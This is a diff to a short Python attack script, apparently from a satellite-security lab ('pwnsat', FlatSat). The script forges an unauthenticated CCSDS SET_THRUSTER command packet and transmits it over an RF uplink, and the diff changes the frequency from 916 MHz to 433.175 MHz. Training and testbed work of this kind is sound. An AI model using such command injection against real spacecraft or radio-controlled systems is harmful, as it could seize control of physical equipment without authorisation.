@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 """
 Attack 03: Unauthenticated SET_THRUSTER Command Injection (RF Variant via Radio 1 RF Uplink)
-Transmits unauthenticated SET_THRUSTER command (APID 0x04) over-the-air on 916 MHz.
+Transmits unauthenticated SET_THRUSTER command (APID 0x04) over-the-air on 433.175 MHz.
 """
 import os
 import sys
@@ -12,10 +12,10 @@ from pwnsat_packets import build_ccsds_packet
 from pwnsat_rf import FlatSatRF
 
 def main():
-    print("[+] Attack 03: Unauthenticated SET_THRUSTER Command Injection (Over-The-Air RF 916 MHz Variant)")
+    print("[+] Attack 03: Unauthenticated SET_THRUSTER Command Injection (Over-The-Air RF 433.175 MHz Variant)")
     rf = FlatSatRF()
     packet = build_ccsds_packet(apid=0x04, payload=b"\x01\x64")
-    print("[*] Transmitting forged SET_THRUSTER packet over 916.0 MHz uplink...")
+    print("[*] Transmitting forged SET_THRUSTER packet over 433.175 MHz uplink...")
     rf.transmit_rf(packet)
     print("[✓] RF Thruster command transmitted. NeoPixel LED set to Yellow.")
 
